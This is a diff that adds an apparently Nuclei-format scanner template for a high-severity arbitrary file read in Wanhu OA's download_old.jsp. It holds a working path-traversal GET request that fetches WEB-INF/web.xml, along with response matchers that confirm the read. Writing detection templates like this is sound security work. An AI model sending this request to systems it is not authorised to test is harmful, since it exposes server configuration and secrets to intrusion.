@@ -1,0 +1,24 @@
+id: wanhu-download-old-file-read
+info:
+  name: Wanhu OA download_old.jsp - Arbitrary File Read
+  severity: high
+  tags:
+  - wanhu
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/defaultroot/download_old.jsp?path=..&name=x&FileName=WEB-INF/web.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <?xml version=
+    - web-app
+    - display-name
+  - type: status
+    status:
+    - 200
